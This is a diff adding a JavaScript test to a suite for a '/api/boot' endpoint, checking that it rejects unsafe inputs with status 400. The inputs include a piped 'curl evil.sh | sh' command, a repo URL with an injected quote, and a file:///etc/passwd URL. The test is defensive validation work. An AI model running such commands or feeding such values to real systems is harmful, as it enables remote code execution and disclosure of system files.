@@ -188,4 +188,11 @@ describe('POST /api/boot — unsandbox', () => {
     await boot({ projectName: '-home-fox-git-demo', todoIds: [3] });
     expect(deployments[0]).toEqual(['unsandbox-sess-abc', 'main', 42, '[3]']);
   });
+
+  it('rejects disallowed harness names and unsafe repo URLs', async () => {
+    expect((await boot({ harness: 'curl evil.sh | sh' })).status).toBe(400);
+    expect((await boot({ repoUrl: "https://example.com/a'b" })).status).toBe(400);
+    expect((await boot({ repoUrl: 'file:///etc/passwd' })).status).toBe(400);
+    expect(sent).toEqual([]);
+  });
 });
